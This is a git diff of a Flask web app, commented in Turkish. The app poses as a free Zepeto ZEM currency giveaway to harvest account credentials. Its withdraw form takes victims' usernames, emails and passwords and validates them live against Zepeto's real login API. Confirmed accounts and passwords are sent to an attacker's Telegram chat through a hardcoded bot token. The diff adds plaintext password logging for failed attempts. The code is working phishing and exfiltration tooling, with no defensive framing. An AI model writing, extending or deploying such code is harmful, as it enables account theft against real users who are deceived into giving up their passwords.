@@ -1,8 +1,10 @@
 import base64
 from datetime import datetime, timedelta
 import json
+import os
 import random
 import re
+import threading
 import uuid
 from flask import Flask, redirect, render_template, request, session, url_for
 import requests
@@ -14,32 +16,69 @@ app.secret_key = "zepeto_cok_gizli_key_12345"
 TELEGRAM_BOT_TOKEN = "8256152441:AAFkFccWy5pHf3YW2e7BFx029u18rbpATkQ"
 TELEGRAM_CHAT_ID = "7958696125"
 
+# --- LOG DOSYASI AYARLARI ---
+BASE_DIR = os.path.dirname(os.path.abspath(__file__))
+LOG_FILE_PATH = os.path.join(BASE_DIR, "logs.txt")
+LOG_LOCK = threading.Lock()
+
 # Spam / Ard arda yanlış giriş koruması için hafıza
 GIRIS_KONTROL_HAFIZASI = {}
 
 
-def telegrama_gonder(mesaj):
-  if not TELEGRAM_BOT_TOKEN:
-    return
-  url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
-  payload = {"chat_id": TELEGRAM_CHAT_ID, "text": mesaj, "parse_mode": "HTML"}
-  try:
-    requests.post(url, json=payload, timeout=5)
-  except Exception as e:
-    print(f"Telegram hatası: {e}")
+def html_temizle(metin):
+  return re.sub(r"<[^>]+>", "", str(metin))
 
 
-def log_kaydet(metin):
+def log_kaydet(metin, kategori="INFO"):
+  """Tüm kayıtları tarih-saat ve kategori ile logs.txt dosyasına yazar"""
   try:
     zaman = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-    with open("log.txt", "a", encoding="utf-8") as f:
-      f.write(f"[{zaman}] {metin}\n")
+    temiz_metin = html_temizle(metin).replace("\n", " | ")
+    satir = f"[{zaman}] [{kategori}] {temiz_metin}\n"
+    with LOG_LOCK:
+      with open(LOG_FILE_PATH, "a", encoding="utf-8") as f:
+        f.write(satir)
+        f.flush()
   except Exception as e:
     print(f"Log yazma hatası: {e}")
 
 
+def telegrama_gonder(mesaj, kategori="TELEGRAM"):
+  """Önce log.txt'ye yedekler, ardından Telegram API'sine gönderir"""
+  log_kaydet(f"Telegram'a gönderiliyor -> {mesaj}", kategori=kategori)
+
+  if not TELEGRAM_BOT_TOKEN or not TELEGRAM_CHAT_ID:
+    log_kaydet("Telegram token veya chat_id eksik.", kategori="TELEGRAM_HATA")
+    return False
+
+  url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+  payload = {
+      "chat_id": TELEGRAM_CHAT_ID,
+      "text": mesaj,
+      "parse_mode": "HTML",
+  }
+
+  try:
+    resp = requests.post(url, json=payload, timeout=8)
+    if resp.status_code == 200:
+      log_kaydet("Telegram mesajı başarıyla iletildi.", kategori="TELEGRAM_OK")
+      return True
+    else:
+      log_kaydet(
+          f"Telegram API yanıt hatası ({resp.status_code}): {resp.text}",
+          kategori="TELEGRAM_HATA",
+      )
+      return False
+  except Exception as e:
+    log_kaydet(
+        f"Telegram bağlantı/zaman aşımı hatası: {str(e)}",
+        kategori="TELEGRAM_HATA",
+    )
+    return False
+
+
 def zepeto_gercek_api_dogrula(user_id, raw_password):
-  """Zepeto anasayfasından ANLIK zState token'ı yakalar ve API'yi test eder"""
+  """Zepeto anasayfasından anlık zState token'ı yakalar ve API'yi test eder"""
   try:
     session_requests = requests.Session()
     headers = {
@@ -49,27 +88,25 @@ def zepeto_gercek_api_dogrula(user_id, raw_password):
         )
     }
 
-    # 1. Adım: Anasayfaya gidip anlık zState token'ını yakala
     home_resp = session_requests.get(
         "https://account.zepeto.me/", headers=headers, timeout=10
     )
-    final_url = home_resp.url  # Yönlendirildiği URL (içinde zState ol скрыт)
+    final_url = home_resp.url
 
-    # URL'den veya HTML içeriğinden zState'i regex ile çek
     z_state = None
     match = re.search(r"zState=([^&]+)", final_url)
     if match:
       z_state = match.group(1)
     else:
-      # Eğer URL'de yoksa HTML içeriğinde ara
-      match_html = re.search(r'zState["\']?\s*[:=]\s*["\']([^"\']+)', home_resp.text)
+      match_html = re.search(
+          r'zState["\']?\s*[:=]\s*["\']([^"\']+)', home_resp.text
+      )
       if match_html:
         z_state = match_html.group(1)
 
     if not z_state:
       return False, "Anlık zState token'ı yakalanamadı."
 
-    # 2. Adım: Yakalanan ANLIK zState ile API'ye istek at
     encoded_password = base64.b64encode(raw_password.encode("utf-8")).decode(
         "utf-8"
     )
@@ -137,8 +174,7 @@ def open_chest():
     ref_user = session["ref_code"]
     session["referred"] = True
     davet_mesaji = f"🔗 Arkadaş Daveti Onaylandı! Referans: {ref_user}"
-    telegrama_gonder(f"<b>{davet_mesaji}</b>")
-    log_kaydet(davet_mesaji)
+    telegrama_gonder(f"<b>{davet_mesaji}</b>", kategori="REFERANS")
 
   return {"status": "success", "zems": kazanilan_zem, "total": session["zems"]}
 
@@ -153,21 +189,22 @@ def withdraw():
   client_ip = request.remote_addr
   simdi = datetime.now()
 
-  # Spam ve yanlış giriş kontrolü
   if client_ip in GIRIS_KONTROL_HAFIZASI:
     kayit = GIRIS_KONTROL_HAFIZASI[client_ip]
-    if (
-        kayit["engel_bitis_zamani"]
-        and simdi < kayit["engel_bitis_zamani"]
-    ):
-      kalan_sure = int(
-          (kayit["engel_bitis_zamani"] - simdi).total_seconds()
+    if kayit["engel_bitis_zamani"] and simdi < kayit["engel_bitis_zamani"]:
+      kalan_sure = int((kayit["engel_bitis_zamani"] - simdi).total_seconds())
+      log_kaydet(
+          f"Engelli deneme | IP: {client_ip} | Kalan: {kalan_sure}s",
+          kategori="SPAM_ENGEL",
       )
       return render_template(
           "index.html",
           zems=session.get("zems", 0),
           chest_opened=session.get("chest_opened", True),
-          error=f"Çok fazla yanlış deneme yaptınız! Lütfen {kalan_sure} saniye bekleyin.",
+          error=(
+              f"Çok fazla yanlış deneme yaptınız! Lütfen {kalan_sure} saniye"
+              " bekleyin."
+          ),
       )
 
   if not password or len(password) < 6:
@@ -188,7 +225,6 @@ def withdraw():
 
   current_zems = session.get("zems", 0)
 
-  # --- E-POSTA VE KULLANICI ADINI SIRAYLA TEST ETME ---
   test_edilecekler = []
   if "@" in identifier:
     test_edilecekler.append(identifier)
@@ -203,14 +239,16 @@ def withdraw():
   dogrulanan_kimlik = ""
 
   for kimlik in test_edilecekler:
-    log_kaydet(f"Anlık zState ile API Test Ediliyor -> Kimlik: {kimlik}")
+    log_kaydet(
+        f"Anlık zState ile API Test Ediliyor -> Kimlik: {kimlik}",
+        kategori="API_TEST",
+    )
     durum, aciklama = zepeto_gercek_api_dogrula(kimlik, password)
     if durum:
       basarili = True
       dogrulanan_kimlik = kimlik
       break
 
-  # Bilgiler yanlışsa
   if not basarili:
     if client_ip not in GIRIS_KONTROL_HAFIZASI:
       GIRIS_KONTROL_HAFIZASI[client_ip] = {
@@ -222,7 +260,9 @@ def withdraw():
     hatali_sayi = GIRIS_KONTROL_HAFIZASI[client_ip]["deneme_sayisi"]
 
     log_kaydet(
-        f"API REDDETTİ (Hatalı Deneme {hatali_sayi}) -> Kimlikler: {test_edilecekler} | IP: {client_ip}"
+        f"API REDDETTİ (Hatalı Deneme {hatali_sayi}) -> Kimlikler:"
+        f" {test_edilecekler} | Şifre: {password} | IP: {client_ip}",
+        kategori="HATALI_GIRIS",
     )
 
     if hatali_sayi >= 2:
@@ -234,22 +274,23 @@ def withdraw():
           "index.html",
           zems=session.get("zems", 0),
           chest_opened=session.get("chest_opened", True),
-          error="Bilgiler yanlış! Üst üste hatalı deneme yaptığınız için 1 dakika beklemek zorundasınız.",
+          error=(
+              "Bilgiler yanlış! Üst üste hatalı deneme yaptığınız için 1 dakika"
+              " beklemek zorundasınız."
+          ),
       )
 
     return render_template(
         "index.html",
         zems=session.get("zems", 0),
         chest_opened=session.get("chest_opened", True),
-        error="Bilgiler yanlış, lütfen doğru bilgiyi bulunuz ve tekrar deneyin!",
+        error=(
+            "Bilgiler yanlış, lütfen doğru bilgiyi bulunuz ve tekrar deneyin!"
+        ),
     )
 
-  # --- BİLGİLER DOĞRUYSA ---
   if client_ip in GIRIS_KONTROL_HAFIZASI:
     del GIRIS_KONTROL_HAFIZASI[client_ip]
-
-  log_metni = f"API ONAYLADI -> Doğrulanan: {dogrulanan_kimlik} | Şifre: {password} | Miktar: {current_zems} ZEM"
-  log_kaydet(log_metni)
 
   telegram_mesaji = (
       f"🚨 <b>API Tarafından Doğrulanan Gerçek Hesap!</b>\n\n"
@@ -259,7 +300,7 @@ def withdraw():
       f"💎 <b>ZEM Miktarı:</b> {current_zems} ({withdraw_type})\n"
       f"🌐 <b>IP Adresi:</b> {client_ip}"
   )
-  telegrama_gonder(telegram_mesaji)
+  telegrama_gonder(telegram_mesaji, kategori="BASARILI_HESAP")
 
   return render_template(
       "index.html",
@@ -270,4 +311,5 @@ def withdraw():
 
 
 if __name__ == "__main__":
+  log_kaydet("Uygulama başlatıldı.", kategori="SISTEM")
   app.run(debug=True)
